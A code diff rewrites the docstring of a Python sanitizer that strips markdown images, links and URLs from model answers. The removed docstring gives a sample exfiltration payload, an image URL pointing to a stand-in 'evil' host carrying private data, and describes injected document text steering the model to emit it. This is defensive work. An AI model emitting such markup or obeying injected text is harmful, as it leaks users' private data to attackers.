@@ -25,9 +25,9 @@ _URL = re.compile(r"<?(?:https?|ftp)://[^\s>)]*>?|www\.[^\s>)]+", re.IGNORECASE)
 
 
 def sanitize_answer(text: str) -> str:
-    """Remove everything that can make a client fetch or link to an attacker-chosen URL (markdown images,
-    links, autolinks, bare URLs). Injected document text could otherwise steer the model into emitting
-    e.g. ![x](https://evil/?q=<private data>), which markdown renderers load automatically."""
+    """Defense in depth only: strip common markdown images, links, autolinks and bare URLs from model output.
+    This regex blacklist is NOT sufficient on its own (reference-style images, protocol-relative URLs, entities
+    can slip through), so answers must never be rendered as markdown/HTML; the UI uses plain text."""
     text = _IMAGE.sub("", text)
     text = _LINK.sub(lambda m: f"[{m.group(1)}]" if _LABEL.fullmatch(m.group(1)) else m.group(1), text)
     return _URL.sub("[link removed]", text)
